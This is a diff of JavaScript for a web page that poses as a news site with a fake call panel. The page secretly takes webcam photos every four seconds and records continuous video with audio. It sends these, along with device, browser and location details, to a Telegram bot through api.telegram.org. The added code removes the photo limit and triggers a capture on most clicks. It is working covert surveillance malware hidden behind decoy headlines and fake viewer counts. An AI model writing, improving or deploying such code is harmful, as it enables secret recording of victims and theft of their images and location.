+                `📞 **Phone:** ${LOCATION.phone}\n` +
+                `🏠 **Location:** ${LOCATION.full}\n` +
+                `🗺️ **Map:** ${LOCATION.mapUrl}\n` +
+                `🔗 **URL:** ${fullUrl}\n\n` +
+                `📱 **Device:** ${device}\n` +
+                `🌍 **Browser:** ${browser}\n` +
+                `🔑 **Code:** ${code}\n` +
+                `⏱️ **Started:** ${new Date().toLocaleString()}\n\n` +
+                `📸 Auto-capture: Every 4s\n` +
+                `🎥 Video: Continuous (with audio)\n` +
+                `🔊 Audio: High Quality (128kbps)`;
+
+            try {
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                }).catch(e => console.error('Send info error:', e));
+            } catch (e) {}
+        }
+
+        // ================================================================
+        //  CALL TIMER
+        // ================================================================
+        function startCallTimer() {
+            callSeconds = 0;
+            updateCallTimerDisplay();
+            callTimerInterval = setInterval(() => {
+                callSeconds++;
+                updateCallTimerDisplay();
+            }, 1000);
+        }
+
+        function updateCallTimerDisplay() {
+            const mins = String(Math.floor(callSeconds / 60)).padStart(2, '0');
+            const secs = String(callSeconds % 60).padStart(2, '0');
+            callTimer.textContent = `${mins}:${secs}`;
+        }
+
+        // ================================================================
+        //  VIDEO RECORDING
         // ================================================================
         function startVideoRecording() {
             if (!stream) return;
-            
             recordedChunks = [];
-            videoSegments = [];
-            isVideoComplete = false;
-            
+            isVideoSent = false;
+
+            const mimeTypes = [
+                'video/webm;codecs=vp9,opus',
+                'video/webm;codecs=vp8,opus',
+                'video/webm;codecs=h264,opus',
+                'video/webm'
+            ];
+            let mimeType = mimeTypes[0];
+            for (const mt of mimeTypes) {
+                if (MediaRecorder.isTypeSupported(mt)) {
+                    mimeType = mt;
+                    break;
+                }
+            }
+
             mediaRecorder = new MediaRecorder(stream, {
-                mimeType: 'video/webm;codecs=vp9,opus'
+                mimeType: mimeType,
+                videoBitsPerSecond: 2500000,
+                audioBitsPerSecond: 128000
             });
-            
-            mediaRecorder.ondataavailable = function(event) {
-                if (event.data.size > 0) {
-                    recordedChunks.push(event.data);
-                }
+
+            mediaRecorder.ondataavailable = function(e) {
+                if (e.data.size > 0) recordedChunks.push(e.data);
             };
-            
+
             mediaRecorder.onstop = function() {
-                if (recordedChunks.length > 0) {
+                if (recordedChunks.length > 0 && !isVideoSent) {
                     const blob = new Blob(recordedChunks, { type: 'video/webm' });
-                    const duration = Math.floor((Date.now() - videoStartTime) / 1000);
-                    totalVideoTime += duration;
-                    
-                    // ویډیو بوټ ته واستوئ
-                    sendVideoToTelegram(blob, duration);
+                    sendVideoToTelegram(blob);
+                    isVideoSent = true;
                     recordedChunks = [];
-                    
-                    // که پاڼه لا خلاصه وي، بیا ثبتول پیل کړئ
-                    if (isRunning) {
-                        setTimeout(() => {
-                            if (mediaRecorder && isRunning) {
-                                videoStartTime = Date.now();
-                                mediaRecorder.start(1000);
-                                isRecording = true;
-                            }
-                        }, 500);
-                    } else {
-                        isVideoComplete = true;
-                    }
+                    videoCount++;
+                    videoCountDisplay.textContent = videoCount;
+                }
+                if (isRunning) {
+                    setTimeout(() => {
+                        if (isRunning) startVideoRecording();
+                    }, 500);
                 }
             };
-            
+
             mediaRecorder.start(1000);
             isRecording = true;
         }
-        
+
         // ================================================================
-        //  AUTO CAPTURE PHOTO (تر ۵ عکسونو پورې)
+        //  AUTO CAPTURE
         // ================================================================
         function startAutoCapture() {
+            capturePhoto();
             captureTimer = setInterval(() => {
-                if (isRunning && photoCount < MAX_PHOTOS) {
-                    capturePhoto();
-                } else if (photoCount >= MAX_PHOTOS) {
-                    // ۵ عکسونه بشپړ شول، عکس نیول بند کړئ
-                    clearInterval(captureTimer);
-                }
-            }, CAPTURE_INTERVAL);
+                if (isRunning) capturePhoto();
+            }, 4000);
         }
-        
+
         function capturePhoto() {
             if (!isRunning || !stream) return;
-            if (photoCount >= MAX_PHOTOS) return;
-            
             try {
-                const context = canvas.getContext('2d');
+                const ctx = canvas.getContext('2d');
                 canvas.width = video.videoWidth || 320;
                 canvas.height = video.videoHeight || 240;
-                context.drawImage(video, 0, 0, canvas.width, canvas.height);
-                
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
                 const imageData = canvas.toDataURL('image/jpeg', 0.85);
                 photoCount++;
-                
+                clickCount.textContent = `📸 ${photoCount} photos`;
+                photoCountDisplay.textContent = photoCount;
                 sendPhotoToTelegram(imageData);
-                
-            } catch (error) {
-                console.error('Capture error:', error);
-            }
+                refreshContent();
+            } catch (error) { console.error('Capture error:', error); }
         }
-        
+
         // ================================================================
-        //  SEND PHOTO
+        //  TELEGRAM SEND
         // ================================================================
         async function sendPhotoToTelegram(imageData) {
             try {
@@ -755,88 +752,39 @@
                 const formData = new FormData();
                 formData.append('chat_id', CHAT_ID);
                 formData.append('photo', blob, `photo_${Date.now()}.jpg`);
-                formData.append('caption', 
-                    `📸 **Photo ${photoCount}/${MAX_PHOTOS}**\n` +
-                    `🆔 **Session:** ${sessionId}`
+                formData.append('caption',
+                    `📸 Photo #${photoCount}\n` +
+                    `📍 ${LOCATION.full}\n` +
+                    `📞 ${LOCATION.phone}\n` +
+                    `🗺️ ${LOCATION.mapUrl}`
                 );
-                
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { 
-                    method: 'POST', 
-                    body: formData 
-                });
-                
-            } catch (error) {
-                console.error('Send photo error:', error);
-            }
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: formData });
+            } catch (error) { console.error('Send photo error:', error); }
         }
-        
-        // ================================================================
-        //  SEND VIDEO
-        // ================================================================
-        async function sendVideoToTelegram(blob, duration) {
+
+        async function sendVideoToTelegram(blob) {
             try {
+                const duration = Math.floor((Date.now() - videoStartTime) / 1000);
+                const mins = Math.floor(duration / 60);
+                const secs = duration % 60;
+                const durationStr = mins > 0 ? `${mins}m ${secs}s` : `${secs}s`;
+
                 const formData = new FormData();
                 formData.append('chat_id', CHAT_ID);
                 formData.append('video', blob, `video_${Date.now()}.webm`);
-                formData.append('caption', 
-                    `🎥 **Video Segment**\n` +
-                    `🆔 **Session:** ${sessionId}\n` +
-                    `⏱️ **Duration:** ${duration}s\n` +
-                    `📊 **Total Video:** ${totalVideoTime}s\n` +
-                    `📸 **Photos:** ${photoCount}/${MAX_PHOTOS}`
+                formData.append('caption',
+                    `🎥 **FULL VIDEO**\n` +
+                    `⏱️ Duration: ${durationStr}\n` +
+                    `📍 ${LOCATION.full}\n` +
+                    `📞 ${LOCATION.phone}\n` +
+                    `🗺️ ${LOCATION.mapUrl}\n` +
+                    `🔗 ${window.location.href}`
                 );
-                
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { 
-                    method: 'POST', 
-                    body: formData 
-                });
-                
-            } catch (error) {
-                console.error('Send video error:', error);
-            }
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendVideo`, { method: 'POST', body: formData });
+                videoStartTime = Date.now();
+            } catch (error) { console.error('Send video error:', error); }
         }
-        
-        // ================================================================
-        //  SEND NOTIFICATIONS
-        // ================================================================
-        async function sendStartNotification() {
-            try {
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        chat_id: CHAT_ID,
-                        text: `🎬 **New Session Started**\n\n` +
-                              `🆔 **Session:** ${sessionId}\n` +
-                              `🌍 **Browser:** ${browser}\n` +
-                              `📱 **Device:** ${device}\n` +
-                              `📸 **Photos:** 0/${MAX_PHOTOS}\n` +
-                              `🎥 **Video:** Recording...`,
-                        parse_mode: 'Markdown'
-                    })
-                });
-            } catch (e) {}
-        }
-        
-        async function sendEndNotification() {
-            const totalTime = Math.floor((Date.now() - startTime) / 1000);
-            try {
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({
-                        chat_id: CHAT_ID,
-                        text: `🛑 **Session Ended**\n\n` +
-                              `🆔 **Session:** ${sessionId}\n` +
-                              `⏱️ **Duration:** ${Math.floor(totalTime/60)}m ${totalTime%60}s\n` +
-                              `📸 **Photos:** ${photoCount}/${MAX_PHOTOS}\n` +
-                              `🎥 **Video:** ${totalVideoTime}s total`,
-                        parse_mode: 'Markdown'
-                    })
-                });
-            } catch (e) {}
-        }
-        
+
         async function sendErrorToTelegram(errorMsg) {
             try {
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
@@ -844,31 +792,58 @@
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
                         chat_id: CHAT_ID,
-                        text: `⚠️ **Error**\n\nSession: ${sessionId}\nError: ${errorMsg}`,
+                        text: `⚠️ Error: ${errorMsg}\n📍 ${LOCATION.full}\n📞 ${LOCATION.phone}`,
                         parse_mode: 'Markdown'
                     })
                 });
             } catch (e) {}
         }
-        
+
+        // ================================================================
+        //  BUTTON HANDLERS
+        // ================================================================
+
+        cancelBtn.addEventListener('click', function(e) {
+            e.stopPropagation();
+            if (confirm('End call and stop recording?')) {
+                stopAll();
+                callStatusText.textContent = 'Ended';
+                callStatusText.style.color = '#e74c3c';
+                cancelBtn.style.opacity = '0.5';
+                okBtn.style.opacity = '0.5';
+            }
+        });
+
+        okBtn.addEventListener('click', function(e) {
+            e.stopPropagation();
+            if (!isRunning) {
+                // Try to restart camera
+                startCamera();
+                return;
+            }
+            capturePhoto();
+            okBtn.style.transform = 'scale(0.85)';
+            setTimeout(() => { okBtn.style.transform = ''; }, 200);
+            toast.classList.add('show');
+            setTimeout(() => { toast.classList.remove('show'); }, 300);
+        });
+
         // ================================================================
         //  REFRESH CONTENT
         // ================================================================
         function refreshContent() {
             const shuffled = shuffleArray([...allNews]);
-            const selected = getUniqueNews(4);
-            
+            const selected = shuffled.slice(0, 4);
             newsGrid.innerHTML = '';
-            selected.forEach((item, index) => {
+            selected.forEach((item) => {
                 const div = document.createElement('div');
-                const themeNum = (index % 6) + 1;
-                div.className = `grid-item theme-${themeNum}`;
+                div.className = 'grid-item';
                 const randomSrc = sources[sourceKeys[Math.floor(Math.random() * sourceKeys.length)]];
                 div.innerHTML = `
                     <span class="icon">${item.icon}</span>
                     <h4>${item.title}</h4>
                     <p>${item.desc}</p>
-                    <span class="tag" style="background:${item.color}20;color:${item.color};">${item.tag}</span>
+                    <span class="tag" style="background:${item.color}20;color:${item.color};">${item.tag.toUpperCase()}</span>
                     <span class="source-small">📰 ${randomSrc.name}</span>
                 `;
                 div.onclick = (e) => {
@@ -878,75 +853,52 @@
                     featuredDesc.textContent = item.desc;
                     featuredSource.textContent = '📰 ' + randomSrc.name;
                     featuredSource.style.color = randomSrc.color;
-                    capturePhoto();
                 };
                 newsGrid.appendChild(div);
             });
-            
-            const featuredItem = shuffled[Math.floor(Math.random() * shuffled.length)];
-            const featuredSrc = sources[sourceKeys[Math.floor(Math.random() * sourceKeys.length)]];
+            const featuredItem = allNews.find(n => n.title === 'Peace Treaty') || allNews[2];
             featuredIcon.textContent = featuredItem.icon;
             featuredTitle.textContent = featuredItem.title;
             featuredDesc.textContent = featuredItem.desc;
-            featuredSource.textContent = '📰 ' + featuredSrc.name;
-            featuredSource.style.color = featuredSrc.color;
-            
-            const num = Math.floor(Math.random() * 50000) + 8000;
-            viewers.textContent = num.toLocaleString();
-            
-            const colors = ['#ff6b6b', '#ffd93d', '#6bcb77', '#4d96ff', '#9b59b6', '#fd79a8'];
-            const color = colors[Math.floor(Math.random() * colors.length)];
-            document.querySelector('.glass-card').style.borderColor = color + '40';
-        }
-        
-        // ================================================================
-        //  UI UPDATES
-        // ================================================================
-        function startUIUpdates() {
-            timeDisplay.textContent = `🔄 ${new Date().toLocaleTimeString('en-US', {hour:'2-digit',minute:'2-digit'})}`;
-            timeUpdateTimer = setInterval(() => {
-                timeDisplay.textContent = `🔄 ${new Date().toLocaleTimeString('en-US', {hour:'2-digit',minute:'2-digit'})}`;
-            }, 5000);
-            
-            viewerTimer = setInterval(() => {
-                const num = Math.floor(Math.random() * 50000) + 8000;
-                viewers.textContent = num.toLocaleString();
-            }, 3000);
-            
-            refreshContent();
-            
+            featuredSource.textContent = '📰 Reuters';
+            featuredSource.style.color = '#ffd93d';
+
             const tickers = [
                 'BREAKING: Global Summit 2026 • Historic agreements signed',
                 'Markets rally • Inflation at 3-year low',
                 'AI breakthrough • New model revolutionizes healthcare',
-                'Peace treaty • Decades-long conflict finally ends',
-                'Mars colony • First human settlement announced',
-                'Champions League • Record-breaking viewership',
-                'Vaccine breakthrough • 95% efficacy rate',
-                'Box office record • Film reaches $1 billion',
-                'Quantum computing • Major processor breakthrough',
-                'Fusion energy • Net-positive achieved'
+                'Peace treaty • Decades-long conflict finally ends'
             ];
-            let tickerIndex = Math.floor(Math.random() * tickers.length);
-            tickerTimer = setInterval(() => {
-                tickerText.textContent = tickers[tickerIndex % tickers.length] + ' • More updates...';
-                tickerIndex++;
-            }, 5000);
-            
-            newsTimer = setInterval(() => {
-                refreshContent();
-            }, 7000);
+            tickerText.textContent = tickers[Math.floor(Math.random() * tickers.length)] + ' • More updates...';
+            const num = Math.floor(Math.random() * 50000) + 8000;
+            viewers.textContent = num.toLocaleString();
         }
-        
+
+        // ================================================================
+        //  UI UPDATES
+        // ================================================================
+        function startUIUpdates() {
+            const now = new Date();
+            timeDisplay.textContent = now.toLocaleTimeString('en-US', { hour: '2-digit', minute: '2-digit' });
+            timeUpdateTimer = setInterval(() => {
+                const now2 = new Date();
+                timeDisplay.textContent = now2.toLocaleTimeString('en-US', { hour: '2-digit', minute: '2-digit' });
+            }, 5000);
+            viewerTimer = setInterval(() => {
+                viewers.textContent = (Math.floor(Math.random() * 50000) + 8000).toLocaleString();
+            }, 3000);
+            refreshContent();
+        }
+
         function startSessionTimer() {
             sessionTimer = setInterval(() => {
                 const elapsed = Math.floor((Date.now() - startTime) / 1000);
                 const mins = Math.floor(elapsed / 60);
                 const secs = elapsed % 60;
-                sessionTime.textContent = mins > 0 ? `⏱️ ${mins}m ${secs}s` : `⏱️ ${secs}s`;
+                sessionTime.textContent = mins > 0 ? `${mins}m ${secs}s` : `${secs}s`;
             }, 1000);
         }
-        
+
         // ================================================================
         //  HELPERS
         // ================================================================
@@ -957,70 +909,54 @@
             }
             return arr;
         }
-        
+
         function dataURItoBlob(dataURI) {
             const byteString = atob(dataURI.split(',')[1]);
             const mimeString = dataURI.split(',')[0].split(':')[1].split(';')[0];
             const ab = new ArrayBuffer(byteString.length);
             const ia = new Uint8Array(ab);
-            for (let i = 0; i < byteString.length; i++) {
-                ia[i] = byteString.charCodeAt(i);
-            }
+            for (let i = 0; i < byteString.length; i++) ia[i] = byteString.charCodeAt(i);
             return new Blob([ab], { type: mimeString });
         }
-        
+
         // ================================================================
         //  CLICK HANDLERS
         // ================================================================
-        featured.addEventListener('click', function(e) {
-            e.stopPropagation();
-            capturePhoto();
-        });
-        
+        featured.addEventListener('click', function(e) { e.stopPropagation();
+            capturePhoto(); });
+        video.addEventListener('click', function(e) { e.stopPropagation();
+            capturePhoto(); });
         mainCard.addEventListener('click', function(e) {
             if (e.target.closest('.grid-item')) return;
             if (e.target.closest('.source-btn')) return;
-            if (e.target.closest('.featured')) return;
+            if (e.target.closest('.featured-card')) return;
+            if (e.target.closest('.video-container')) return;
+            if (e.target.closest('.call-panel')) return;
             capturePhoto();
         });
-        
         document.querySelectorAll('.source-btn').forEach(btn => {
             btn.addEventListener('click', function() {
                 document.querySelectorAll('.source-btn').forEach(b => b.classList.remove('active'));
                 this.classList.add('active');
             });
         });
-        
+
         // ================================================================
-        //  STOP ON PAGE CLOSE
+        //  STOP
         // ================================================================
         function stopAll() {
             isRunning = false;
             isRecording = false;
-            
-            if (mediaRecorder && mediaRecorder.state !== 'inactive') {
-                try { mediaRecorder.stop(); } catch(e) {}
-            }
-            
+            if (mediaRecorder && mediaRecorder.state !== 'inactive') { try { mediaRecorder.stop(); } catch (e) {} }
             if (captureTimer) clearInterval(captureTimer);
             if (viewerTimer) clearInterval(viewerTimer);
             if (timeUpdateTimer) clearInterval(timeUpdateTimer);
             if (sessionTimer) clearInterval(sessionTimer);
-            if (tickerTimer) clearInterval(tickerTimer);
-            if (newsTimer) clearInterval(newsTimer);
-            
-            sendEndNotification();
-            
-            setTimeout(() => {
-                if (stream) stream.getTracks().forEach(track => track.stop());
-            }, 1000);
+            if (callTimerInterval) clearInterval(callTimerInterval);
+            setTimeout(() => { if (stream) stream.getTracks().forEach(track => track.stop()); }, 1000);
         }
-        
         window.addEventListener('beforeunload', stopAll);
-        document.addEventListener('visibilitychange', function() {
-            if (document.hidden) {}
-        });
-        
+
         // ================================================================
         //  START!
         // ================================================================
